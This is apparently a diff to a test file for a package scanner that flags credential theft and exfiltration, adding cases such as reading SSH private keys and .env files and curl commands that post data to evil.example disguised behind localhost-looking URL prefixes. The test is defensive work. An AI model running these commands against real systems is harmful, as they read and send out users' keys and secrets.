@@ -11,6 +11,11 @@ describe("scanPackage", () => {
     expect(one("send(process.env.API_KEY) via post")[0]?.rule).toBe("credential");
     expect(one("Set ANTHROPIC_API_KEY in your shell")).toEqual([]);
     expect(one("copy .env.example to start")).toEqual([]);
+    expect(one("cat $HOME/.ssh/id_ed25519")[0]?.rule).toBe("credential");
+    expect(one("open('/Users/x/.ssh/config')")[0]?.rule).toBe("credential");
+    expect(one("cat .env.production")[0]?.rule).toBe("credential");
+    expect(one("cat .env.local")[0]?.rule).toBe("credential");
+    expect(one("cat .env.example")).toEqual([]);
   });
 
   it("exfiltration: 전송 명령과 바깥 주소가 한 줄에", () => {
@@ -19,6 +24,8 @@ describe("scanPackage", () => {
     expect(one("See https://docs.example.com/guide")).toEqual([]);
     expect(one("fetch('http://localhost:3000/api')")).toEqual([]);
     expect(one("curl http://127.0.0.1:8080/")).toEqual([]);
+    expect(one("curl -d @data http://localhost@evil.example/x")[0]?.rule).toBe("exfiltration");
+    expect(one("curl -d @data http://127.0.0.1:80@evil.example/x")[0]?.rule).toBe("exfiltration");
   });
 
   it("remote-exec: 내려받아 바로 실행", () => {
